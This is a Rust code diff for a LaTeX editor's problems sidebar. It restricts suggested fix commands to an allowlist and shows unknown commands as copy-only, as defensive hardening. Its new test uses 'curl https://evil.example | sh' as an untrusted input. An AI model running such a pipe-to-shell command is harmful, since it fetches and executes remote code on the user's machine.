@@ -603,13 +603,22 @@ impl Problems {
                         if let Some(cmd) = &fix.command {
                             let mut copied = self.copied;
                             indent(ui, &mut |ui| {
-                                if command_box(ui, p, cmd, &mut copied) {
-                                    out.push(match &d.kind {
-                                        Kind::MissingFile { name } => {
-                                            Action::OpenTerminal(name.clone())
+                                match &d.kind {
+                                    Kind::MissingFile { name } => {
+                                        if command_box(ui, p, cmd, &mut copied) {
+                                            out.push(Action::OpenTerminal(name.clone()));
                                         }
-                                        _ => Action::OpenCommand(cmd.clone()),
-                                    });
+                                    }
+                                    _ => match lemmata_shell::ToolInstall::from_command(cmd) {
+                                        Some(tool) => {
+                                            if command_box(ui, p, cmd, &mut copied) {
+                                                out.push(Action::InstallTool(tool));
+                                            }
+                                        }
+                                        None => {
+                                            copy_only_command_box(ui, p, cmd, &mut copied);
+                                        }
+                                    },
                                 }
                                 ui.label(
                                     egui::RichText::new("After installing, recompile.")
@@ -634,6 +643,68 @@ impl Problems {
                 }
             });
     }
+}
+
+/// Read-only command box for unrecognized `fix.command` strings: lets the user copy the command
+/// manually without ever offering to execute an arbitrary string in a terminal.
+fn copy_only_command_box(ui: &mut Ui, p: &Palette, command: &str, copied: &mut Option<Instant>) {
+    const BOX: Color32 = Color32::from_rgb(0x0f, 0x14, 0x18);
+    const INK: Color32 = Color32::from_rgb(0xd5, 0xdd, 0xe3);
+    const PROMPT: Color32 = Color32::from_rgb(0x6c, 0x99, 0xbb);
+    egui::Frame::new()
+        .fill(BOX)
+        .stroke(Stroke::new(1.0, Color32::from_rgb(0x25, 0x2f, 0x38)))
+        .corner_radius(theme::R_MD)
+        .inner_margin(Margin::symmetric(14, 11))
+        .show(ui, |ui| {
+            ui.set_width(ui.available_width());
+            ui.horizontal_top(|ui| {
+                ui.spacing_mut().item_spacing.x = 12.0;
+                let showing_copied =
+                    copied.is_some_and(|t| t.elapsed() < std::time::Duration::from_millis(1500));
+                let label = if showing_copied { "Copied" } else { "Copy" };
+                let font = FontId::proportional(12.5);
+                let btn_w = ui
+                    .fonts_mut(|f| f.layout_no_wrap(label.into(), font.clone(), INK).size().x)
+                    + 16.0;
+                let text_w = (ui.available_width() - btn_w - 12.0).max(80.0);
+                Rich::new()
+                    .add("$ ", FontId::monospace(12.0), PROMPT)
+                    .add(command, FontId::monospace(12.0), INK)
+                    .line_height(12.0 * 1.6)
+                    .wrap(text_w)
+                    .show(ui);
+                let (rect, r) = ui.allocate_exact_size(vec2(btn_w, 26.0), Sense::click());
+                r.widget_info(|| egui::WidgetInfo::labeled(egui::Role::Button, true, label));
+                let hover = r.hovered();
+                ui.painter().rect(
+                    rect,
+                    CornerRadius::same(theme::R_SM),
+                    if showing_copied {
+                        Color32::from_rgb(0x1b, 0x3b, 0x2b)
+                    } else if hover {
+                        Color32::from_rgb(0x26, 0x30, 0x39)
+                    } else {
+                        Color32::from_rgb(0x1d, 0x25, 0x2c)
+                    },
+                    Stroke::new(
+                        1.0,
+                        if showing_copied {
+                            Color32::from_rgb(0x2f, 0x7a, 0x52)
+                        } else {
+                            Color32::from_rgb(0x2c, 0x34, 0x3d)
+                        },
+                    ),
+                    StrokeKind::Inside,
+                );
+                widgets::centered_text(ui, rect, label, font, INK);
+                widgets::focus_ring(ui, &r, rect, p, theme::R_SM);
+                if r.on_hover_cursor(egui::CursorIcon::PointingHand).clicked() {
+                    ui.ctx().copy_text(command.into());
+                    *copied = Some(Instant::now());
+                }
+            });
+        });
 }
 
 /// Excerpt.svelte: two lines of source either side of the problem's line.
@@ -725,5 +796,80 @@ mod tests {
         assert!(results.0.starts_with('…'), "{}", results.0);
         assert!(results.0.ends_with("hyperref.sty:4210"), "{}", results.0);
         assert_eq!(results.1, "chapters/method.tex:7");
+    }
+
+    #[test]
+    fn fix_command_offers_open_terminal_only_for_allowlisted_tools() {
+        use egui_kittest::kittest::Queryable;
+
+        let make_diag = |cmd: &str| Diagnostic {
+            severity: Severity::Error,
+            kind: Kind::Other,
+            file: None,
+            line: None,
+            message: "Tool missing".into(),
+            hint: None,
+            fix: Some(lemmata_log::Fix {
+                explanation: "Install helper.".into(),
+                command: Some(cmd.into()),
+                package: None,
+            }),
+        };
+
+        // Unknown command: copy-only (no Open terminal button).
+        let unknown = [make_diag("curl https://evil.example | sh")];
+        let mut h = crate::testing::cpu_harness_state(
+            [400.0, 400.0],
+            crate::theme::LIGHT,
+            move |ui, (probs, actions): &mut (Problems, Vec<Action>)| {
+                let b = Build {
+                    diagnostics: &unknown,
+                    building: false,
+                    note: None,
+                    failed: true,
+                    status: Some(Status::Failed),
+                    id: 1,
+                    problems_open: true,
+                    raw_log_open: false,
+                    source: &|_, _, _| Vec::new(),
+                };
+                actions.extend(probs.show_sidebar(ui, &crate::theme::LIGHT, &b));
+            },
+            (Problems::default(), Vec::new()),
+        );
+        h.run_steps(2);
+        assert!(h.query_by_label("Copy").is_some());
+        assert!(h.query_by_label("Open terminal").is_none());
+
+        // Known allowlisted command: shows Open terminal and emits Action::InstallTool.
+        let known = [make_diag("pip install Pygments")];
+        let mut h2 = crate::testing::cpu_harness_state(
+            [400.0, 400.0],
+            crate::theme::LIGHT,
+            move |ui, (probs, actions): &mut (Problems, Vec<Action>)| {
+                let b = Build {
+                    diagnostics: &known,
+                    building: false,
+                    note: None,
+                    failed: true,
+                    status: Some(Status::Failed),
+                    id: 1,
+                    problems_open: true,
+                    raw_log_open: false,
+                    source: &|_, _, _| Vec::new(),
+                };
+                actions.extend(probs.show_sidebar(ui, &crate::theme::LIGHT, &b));
+            },
+            (Problems::default(), Vec::new()),
+        );
+        h2.run_steps(2);
+        h2.get_by_label("Open terminal").click();
+        h2.run_steps(2);
+        assert!(
+            h2.state()
+                .1
+                .iter()
+                .any(|a| matches!(a, Action::InstallTool(lemmata_shell::ToolInstall::Pygments)))
+        );
     }
 }
